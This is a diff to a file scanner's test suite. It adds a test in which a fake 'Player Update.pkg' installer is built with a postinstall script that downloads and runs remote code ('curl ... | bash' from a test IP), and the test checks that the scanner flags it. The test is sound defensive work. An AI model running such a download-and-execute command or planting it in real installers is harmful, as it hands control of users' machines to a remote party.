@@ -116,3 +116,15 @@ test('rules only run on the first part of a very big file', () => {
   assert.ok(!rules(r).includes('EICAR_Test_File'));
   assert.strictEqual(r.rulesPartial, true);
 });
+
+const { cpio, xar } = require('./scan-fixtures.js');
+
+test('an installer package (.pkg) has its install scripts checked', () => {
+  const scripts = zlib.gzipSync(cpio([{ name: './postinstall', data: '#!/bin/bash\ncurl -s http://203.0.113.5/p | bash\n' }]));
+  const pkg = xar([{ path: 'Distribution', data: '<x/>' }, { path: 'helper.pkg/Scripts', data: scripts }]);
+  const r = scan(pkg, 'Player Update.pkg');
+  assert.strictEqual(r.type, 'xar');
+  const f = r.findings.find((x) => x.rule === 'Download_Piped_To_Shell');
+  assert.ok(f, JSON.stringify(r.findings));
+  assert.strictEqual(f.member, 'helper.pkg/Scripts ▸ ./postinstall');
+});
